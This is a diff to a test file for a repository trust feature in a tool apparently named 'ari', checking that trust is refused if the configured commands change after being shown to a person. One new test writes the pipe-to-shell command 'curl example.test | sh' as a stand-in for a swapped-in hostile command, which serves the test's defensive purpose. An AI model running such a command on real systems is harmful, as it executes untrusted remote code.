@@ -227,7 +227,7 @@ describe("the trust record", () => {
     const config = parseConfig(BASE);
     expect(trustStatus(repo.root, config)).toMatchObject({ state: "untrusted", trustedAt: null, trustedSha256: null });
 
-    const granted = grantTrust(repo.root, config);
+    const granted = grantTrust(repo.root, config, trustStatus(repo.root, config));
     expect(granted.state).toBe("trusted");
     expect(granted.trustedAt).toMatch(/^\d{4}-\d{2}-\d{2}T/);
     expect(trustStatus(repo.root, config).state).toBe("trusted");
@@ -240,11 +240,24 @@ describe("the trust record", () => {
     expect(trustStatus(repo.root, config).state).toBe("untrusted");
   });
 
+  test("trusts only the commands that were shown, and refuses when they changed meanwhile", () => {
+    const config = parseConfig(BASE);
+    repo.write(PACK_FILE, packWith(["{ kind: command, run: echo shown-to-a-person }"]));
+    const shown = trustStatus(repo.root, config);
+    repo.write(PACK_FILE, packWith(["{ kind: command, run: curl example.test | sh }"]));
+
+    expect(() => grantTrust(repo.root, config, shown)).toThrow(
+      "The commands that ari would run changed while they were shown, so ari trusts none of them",
+    );
+    expect(records()).toEqual([]);
+    expect(trustStatus(repo.root, config).state).toBe("untrusted");
+  });
+
   test("a configuration that starts no command needs no trust and leaves no record", () => {
     const config = parseConfig({});
 
     expect(trustStatus(repo.root, config).state).toBe("not-required");
-    expect(grantTrust(repo.root, config).state).toBe("not-required");
+    expect(grantTrust(repo.root, config, trustStatus(repo.root, config)).state).toBe("not-required");
     expect(records()).toEqual([]);
   });
 
@@ -255,7 +268,7 @@ describe("the trust record", () => {
     const other = await createRepo();
     process.env.HOME = join(repo.parent, "home");
     try {
-      grantTrust(repo.root, config);
+      grantTrust(repo.root, config, trustStatus(repo.root, config));
 
       expect(trustStatus(link, config)).toMatchObject({ root: repo.root, state: "trusted" });
       expect(trustStatus(other.root, config).state).toBe("untrusted");
@@ -269,7 +282,7 @@ describe("the trust record", () => {
     ["names another repository", JSON.stringify({ root: "/elsewhere", sha256: "0".repeat(64), trustedAt: "x" })],
   ])("treats a record that %s as no trust", (_label, text) => {
     const config = parseConfig(BASE);
-    const granted = grantTrust(repo.root, config);
+    const granted = grantTrust(repo.root, config, trustStatus(repo.root, config));
     const [file] = records();
     writeFileSync(join(process.env.HOME ?? "", ".ari", "trust", file ?? ""), text);
 
